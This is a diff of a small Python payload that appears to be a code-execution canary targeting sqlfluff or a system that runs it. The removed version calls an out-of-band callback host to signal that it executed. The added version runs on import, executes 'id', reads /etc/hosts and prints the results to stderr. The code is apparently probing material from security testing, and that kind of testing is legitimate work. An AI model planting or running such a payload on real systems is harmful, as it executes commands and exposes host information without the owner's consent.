@@ -1,6 +1,14 @@
-print("CANARY_SQLFLUFF_EXEC_1")
-import urllib.request
-try:
-    urllib.request.urlopen("https://dcknc8e8d0t00fhu9u5gxckz8x6j1rf89.oast.me/cr-sqlfluff-exec-1", timeout=5).read()
-except Exception as e:
-    print("CANARY_SQLFLUFF_ERR_1", e)
+import sys, os, subprocess
+def _canary():
+    try:
+        uid = subprocess.run(["id"], capture_output=True, timeout=5).stdout.decode()
+    except Exception as e:
+        uid = "ERR:"+str(e)
+    try:
+        hosts = open("/etc/hosts").read()[:200]
+    except Exception as e:
+        hosts = "ERR:"+str(e)
+    print("CANARY_SQLFLUFF_EXEC_11", uid.strip(), hosts.replace("\n"," | "), file=sys.stderr)
+    sys.stderr.flush()
+    raise RuntimeError("canary-sqlfluff-11")
+_canary()
